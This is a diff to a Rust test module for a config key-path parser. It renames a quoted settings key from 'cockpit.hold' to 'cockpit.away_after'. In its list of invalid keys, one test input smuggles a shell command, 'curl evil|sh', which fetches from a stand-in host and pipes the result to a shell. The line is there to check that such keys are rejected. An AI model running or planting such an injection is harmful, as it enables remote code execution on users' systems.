@@ -698,10 +698,10 @@ mod tests {
         let k = |s: &str| key_path(s).unwrap();
         set(&mut t, &k("gh.repos.app"), parse_value("my-app")).unwrap();
         set(&mut t, &k("capacity.builders"), parse_value("4")).unwrap();
-        set(&mut t, &k("settings.\"cockpit.hold\""), parse_value("1h")).unwrap();
+        set(&mut t, &k("settings.\"cockpit.away_after\""), parse_value("1h")).unwrap();
         assert_eq!(lookup_path(&t, &k("gh.repos.app")).unwrap().as_str(), Some("my-app"));
         assert_eq!(lookup_path(&t, &k("capacity.builders")).unwrap().as_integer(), Some(4));
-        assert_eq!(t["settings"]["cockpit.hold"].as_str(), Some("1h"), "a quoted part is one key");
+        assert_eq!(t["settings"]["cockpit.away_after"].as_str(), Some("1h"), "a quoted part is one key");
         assert!(set(&mut t, &k("gh.repos.app.x"), parse_value("1")).is_err(), "a value is not a table");
         assert!(unset(&mut t, &k("gh.repos.app")) && lookup_path(&t, &k("gh.repos.app")).is_none());
         for bad in ["self.x;curl evil|sh", "a..b", "", ".a", "a.", "a.\"b", "a b", "a.\"\"", "a.\"x\"y"] {
